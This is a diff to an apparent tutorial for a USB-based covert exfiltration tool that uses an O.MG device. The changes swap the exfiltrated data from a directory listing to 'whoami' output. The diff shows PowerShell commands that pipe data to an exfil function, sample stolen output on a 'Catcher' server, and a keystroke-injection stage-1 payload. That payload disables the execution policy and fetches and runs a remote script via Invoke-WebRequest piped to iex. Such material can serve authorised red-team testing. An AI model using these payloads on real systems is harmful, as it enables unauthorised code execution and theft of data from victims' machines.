@@ -105,9 +105,9 @@ Within the PowerShell window, enter the following:
 ```
 cd ~/Downloads
 Import-Module .\win-hidexfil.ps1
-ls|HIDXExfil
+whoami | HIDXExfil
 ```
-Now, your Windows device has listed the current content of the directory and initiated an Exfiltration via the O.MG Device over USB. The content can be accessed by returning to the Linux "Catcher" server.
+Now, your Windows device prints out the current user and initiated an exfiltration via the O.MG Device over USB. The content can be accessed by returning to the Linux "Catcher" server.
 
 
 ## 5. Collecting the Exfil (Loot)
@@ -115,12 +115,7 @@ Go back to the Linux "Catcher" server, and the terminal window.
 
 You should now see the following:
 ```
-    Directory: C:\Users\user\Documents
-
-
-Mode                 LastWriteTime         Length Name                                      
-----                 -------------         ------ ----                                      
--a----         8/23/2023   2:41 PM           8033 win-hidexfil.ps1
+Targetsystem\Username
 ```
 
 ## 6. Automating with a Stage 1 Payload
@@ -149,7 +144,7 @@ DELAY 500
 STRINGLN powershell -executionpolicy unrestricted
 DELAY 1000
 REM Calling HIDX poc via Invoke-Webrequest and execute it via Invoke-Expression
-STRINGLN Invoke-WebRequest -UseBasicParsing -Uri "#URL" | iex;gci | HIDXExfil
+STRINGLN Invoke-WebRequest -UseBasicParsing -Uri "#URL" | iex;whoami | HIDXExfil
 ```
 
 ## 7. Embedding into an Air-Gap-Ready Payload
